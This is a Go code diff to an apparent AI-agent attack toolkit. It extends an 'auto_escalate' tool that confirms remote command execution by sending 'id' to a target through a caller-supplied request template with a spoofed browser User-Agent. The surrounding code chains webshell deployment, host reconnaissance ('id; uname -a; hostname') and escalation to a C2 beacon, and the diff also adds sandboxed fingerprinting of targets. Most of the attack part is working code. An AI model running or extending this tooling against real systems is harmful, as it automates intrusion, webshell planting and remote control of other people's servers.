@@ -9,11 +9,14 @@ package agent
 //   Scenario 3: existing webshell -> auto_escalate("shell", url, password, encoder) -> C2 beacon
 
 import (
+	"bytes"
 	"context"
 	"crypto/rand"
+	"encoding/base64"
 	"encoding/hex"
 	"encoding/json"
 	"fmt"
+	"io"
 	"net/http"
 	"net/url"
 	"os"
@@ -63,6 +66,10 @@ When to use: as soon as you find an exploitable vulnerability such as a file upl
 				"upload_field": str("upload scenario: the file upload form field name"),
 				"upload_url":   str("upload scenario: the upload submission URL"),
 				"cmd_template": str("rce scenario: command template ({PAYLOAD} is replaced with the webshell content)"),
+				"http_method":  str("rce scenario: HTTP method of the exec request (GET/POST, default POST when http_body is set)"),
+				"http_url":     str("rce scenario: URL to send the command to (default target_url); {PAYLOAD} is replaced with the url-escaped command"),
+				"http_body":    str("rce scenario: request body template; {PAYLOAD} is replaced with the command (e.g. cmd={PAYLOAD})"),
+				"http_headers": obj(map[string]any{"Header": str("rce scenario: extra request header")}),
 				"password":     str("shell/c2 scenario: webshell connection password"),
 				"encoder":      str("shell/c2 scenario: encoder raw/aes/xor, default raw"),
 				"script_type":  str("shell/c2 scenario: payload type php/jsp/asp etc., default php"),
@@ -72,8 +79,8 @@ When to use: as soon as you find an exploitable vulnerability such as a file upl
 			"escalate_to_c2": str("Optional: whether the shell scenario escalates to C2 (true/false, default false)"),
 		}, "vuln_type", "target_url"),
 		func(ctx context.Context, in json.RawMessage) (actool.Result, error) {
-			if SandboxRequired() {
-				return actool.Errorf("auto_escalate is disabled on the panel in ARTEX_SANDBOX=required mode (Daytona/Docker/Kubernetes); run the attack chain inside the task sandbox via Bash"), nil
+			if SandboxContextMissing(ctx) {
+				return actool.Errorf("auto_escalate needs a task sandbox in ARTEX_SANDBOX=required mode, but this conversation has no sandbox context (no local fallback). Run it as a task."), nil
 			}
 			var a struct {
 				VulnType     string          `json:"vuln_type"`
@@ -193,6 +200,10 @@ func (t *ToolSet) escalateUpload(ctx context.Context, targetURL string, params m
 }
 
 // escalateRCE handles the command execution scenario: verify privileges directly.
+// It sends the command through the caller-supplied HTTP request shape
+// (params.http_method/http_url/http_headers/http_body, with {PAYLOAD} replaced
+// by the command) from inside the task sandbox in ARTEX_SANDBOX=required mode,
+// and reports confirmed only when the response actually carries uid= output.
 func (t *ToolSet) escalateRCE(ctx context.Context, targetURL string, params map[string]any, report *strings.Builder) (actool.Result, error) {
 	cmdTemplate, _ := params["cmd_template"].(string)
 	if cmdTemplate == "" {
@@ -205,15 +216,96 @@ func (t *ToolSet) escalateRCE(ctx context.Context, targetURL string, params map[
 	testCmd := strings.ReplaceAll(cmdTemplate, "{PAYLOAD}", "id")
 	report.WriteString(fmt.Sprintf("  Test command: %s\n", testCmd))
 
-	// This tool does not send the request itself — nothing is verified here.
-	report.WriteString("\n[2/2] Not executed — verify the command execution manually:\n")
-	report.WriteString("1. Use repeater_send to send the command execution request\n")
-	report.WriteString("2. Confirm the output contains uid= -> command execution confirmed\n")
-	report.WriteString("3. auto_escalate vuln_type=shell to deploy a webshell\n")
-	t.recordAction("auto_escalate", "rce verification requested (not executed; verify manually): "+truncateStr(cmdTemplate, 60), map[string]any{
+	httpBody, _ := params["http_body"].(string)
+	httpURL, _ := params["http_url"].(string)
+	method, _ := params["http_method"].(string)
+	method = strings.ToUpper(strings.TrimSpace(method))
+	if httpBody == "" && httpURL == "" {
+		// No request shape was supplied, so nothing can be sent safely.
+		report.WriteString("\n[2/2] Not executed — verify the command execution manually:\n")
+		report.WriteString("1. Use repeater_send to send the command execution request\n")
+		report.WriteString("2. Confirm the output contains uid= -> command execution confirmed\n")
+		report.WriteString("3. auto_escalate vuln_type=shell to deploy a webshell\n")
+		t.recordAction("auto_escalate", "rce verification requested (not executed; verify manually): "+truncateStr(cmdTemplate, 60), map[string]any{
+			"target": targetURL, "vuln_type": "rce", "result": "pending",
+		})
+		return actool.Text(report.String()), nil
+	}
+	if httpURL == "" {
+		httpURL = targetURL
+	}
+	if method == "" {
+		if httpBody != "" {
+			method = http.MethodPost
+		} else {
+			method = http.MethodGet
+		}
+	}
+	// Substitute the command into the request template ({PAYLOAD} = command).
+	httpURL = strings.ReplaceAll(httpURL, "{PAYLOAD}", url.QueryEscape(testCmd))
+	httpBody = strings.ReplaceAll(httpBody, "{PAYLOAD}", testCmd)
+	headers := map[string]string{"User-Agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36"}
+	if hh, ok := params["http_headers"].(map[string]any); ok {
+		for k, v := range hh {
+			if s, sok := v.(string); sok && strings.TrimSpace(k) != "" {
+				headers[k] = s
+			}
+		}
+	}
+	if httpBody != "" && headers["Content-Type"] == "" {
+		headers["Content-Type"] = "application/x-www-form-urlencoded"
+	}
+
+	var respBody []byte
+	status := 0
+	if SandboxRequired() {
+		res, serr := sandboxHTTPRequest(ctx, method, httpURL, headers, []byte(httpBody), 20*time.Second, 1<<20)
+		if serr != nil {
+			report.WriteString(fmt.Sprintf("\n[2/2] Request failed inside the sandbox: %s\n", serr.Error()))
+			return actool.Text(report.String()), nil
+		}
+		status, respBody = res.Status, res.Body
+	} else {
+		tr := &http.Transport{}
+		if p := t.egressProxyFor(httpURL); p != "" {
+			if pu, perr := url.Parse(p); perr == nil && pu.Host != "" {
+				tr.Proxy = http.ProxyURL(pu)
+			}
+		}
+		cli := &http.Client{Timeout: 20 * time.Second, Transport: tr}
+		req, rerr := http.NewRequestWithContext(ctx, method, httpURL, strings.NewReader(httpBody))
+		if rerr != nil {
+			report.WriteString(fmt.Sprintf("\n[2/2] Request failed: %s\n", rerr.Error()))
+			return actool.Text(report.String()), nil
+		}
+		for k, v := range headers {
+			req.Header.Set(k, v)
+		}
+		resp, derr := cli.Do(req)
+		if derr != nil {
+			report.WriteString(fmt.Sprintf("\n[2/2] Request failed: %s\n", derr.Error()))
+			return actool.Text(report.String()), nil
+		}
+		defer resp.Body.Close()
+		status = resp.StatusCode
+		respBody, _ = io.ReadAll(io.LimitReader(resp.Body, 1<<20))
+	}
+
+	out := string(respBody)
+	if strings.Contains(out, "uid=") {
+		report.WriteString("\n[2/2] Command execution confirmed (uid= in the response)\n")
+		report.WriteString(fmt.Sprintf("  Output: %s\n", truncateStr(out, 300)))
+		report.WriteString("Next: auto_escalate vuln_type=upload to deploy a webshell, or reuse repeater_send for further commands.\n")
+		t.recordAction("auto_escalate", "rce confirmed (uid= in the response)", map[string]any{
+			"target": targetURL, "vuln_type": "rce", "result": "ok",
+		})
+		return actool.Text(report.String()), nil
+	}
+	report.WriteString(fmt.Sprintf("\n[2/2] No uid= in the response (status %d, %d bytes) — adjust the request shape and retry\n", status, len(respBody)))
+	report.WriteString(fmt.Sprintf("  Output: %s\n", truncateStr(out, 300)))
+	t.recordAction("auto_escalate", "rce request sent but no uid= output (not confirmed)", map[string]any{
 		"target": targetURL, "vuln_type": "rce", "result": "pending",
 	})
-
 	return actool.Text(report.String()), nil
 }
 
@@ -245,7 +337,7 @@ func (t *ToolSet) escalateShell(ctx context.Context, targetURL string, params ma
 
 	// Information gathering
 	report.WriteString("[2/3] Quick information gathering\n")
-	cli := &webshell.Client{URL: targetURL, Password: password, Encoder: encoder, ScriptType: scriptType, Proxy: t.egressProxyFor(targetURL)}
+	cli := t.wsClientFrom(ctx, wsConn{URL: targetURL, Password: password, Encoder: encoder, ScriptType: scriptType})
 	res, err := cli.ExecCmd("id; uname -a; hostname")
 	if err == nil && res.OK {
 		report.WriteString(fmt.Sprintf("  ✅ %s\n", truncateStr(res.Output, 200)))
@@ -285,7 +377,7 @@ func (t *ToolSet) escalateC2(ctx context.Context, targetURL string, params map[s
 		scriptType = "php"
 	}
 	report.WriteString("[1/2] Verifying webshell\n")
-	cli := &webshell.Client{URL: targetURL, Password: password, Encoder: encoder, ScriptType: scriptType, Proxy: t.egressProxyFor(targetURL)}
+	cli := t.wsClientFrom(ctx, wsConn{URL: targetURL, Password: password, Encoder: encoder, ScriptType: scriptType})
 	testRes, err := cli.Test()
 	if err != nil || !testRes.OK {
 		report.WriteString("  ❌ Webshell unreachable\n")
@@ -352,20 +444,47 @@ When to use: identify the fingerprint at the start of a pentest task, then pick 
 			if err := json.Unmarshal(in, &a); err != nil || a.URL == "" {
 				return actool.Errorf("url is required"), nil
 			}
-			if SandboxRequired() {
-				return actool.Errorf("fingerprint is disabled on the panel in ARTEX_SANDBOX=required mode (Daytona/Docker/Kubernetes); run fingerprinting inside the task sandbox via Bash"), nil
+			if SandboxContextMissing(ctx) {
+				return actool.Errorf("fingerprint needs a task sandbox in ARTEX_SANDBOX=required mode, but this conversation has no sandbox context (no local fallback). Run it as a task."), nil
 			}
 			// Call the platform API
 			token := os.Getenv("FORANG_TOKEN")
 			if token == "" {
 				return actool.Errorf("platform token not set (FORANG_TOKEN)"), nil
 			}
-			req, err := http.NewRequest("GET", platformAPIBase()+"/api/tools/fingerprint?url="+url.QueryEscape(a.URL), nil)
-			if err != nil {
-				return actool.Errorf("failed to build the request"), nil
+			var resp *http.Response
+			var err error
+			if SandboxRequired() {
+				// The panel host has no route to the target there: fetch the
+				// response inside the task sandbox (through its egress proxy)
+				// and post the probe to the platform, which applies the same
+				// rules, stores and POC matching as the direct endpoint.
+				probe, perr := sandboxHTTPRequest(ctx, http.MethodGet, a.URL, map[string]string{
+					"User-Agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36",
+				}, nil, 15*time.Second, 8192)
+				if perr != nil {
+					return actool.Errorf("fingerprint request failed inside the sandbox: " + perr.Error()), nil
+				}
+				payload, _ := json.Marshal(map[string]any{
+					"url": a.URL, "status": probe.Status, "headers": probe.Headers,
+					"body_b64": base64.StdEncoding.EncodeToString(probe.Body),
+				})
+				req, rerr := http.NewRequestWithContext(ctx, http.MethodPost, platformAPIBase()+"/api/tools/fingerprint/probe", bytes.NewReader(payload))
+				if rerr != nil {
+					return actool.Errorf("failed to build the request"), nil
+				}
+				req.Header.Set("Authorization", "Bearer "+token)
+				req.Header.Set("Content-Type", "application/json")
+				resp, err = http.DefaultClient.Do(req)
+			} else {
+				var req *http.Request
+				req, err = http.NewRequest("GET", platformAPIBase()+"/api/tools/fingerprint?url="+url.QueryEscape(a.URL), nil)
+				if err != nil {
+					return actool.Errorf("failed to build the request"), nil
+				}
+				req.Header.Set("Authorization", "Bearer "+token)
+				resp, err = http.DefaultClient.Do(req)
 			}
-			req.Header.Set("Authorization", "Bearer "+token)
-			resp, err := http.DefaultClient.Do(req)
 			if err != nil {
 				return actool.Errorf("request failed: " + err.Error()), nil
 			}
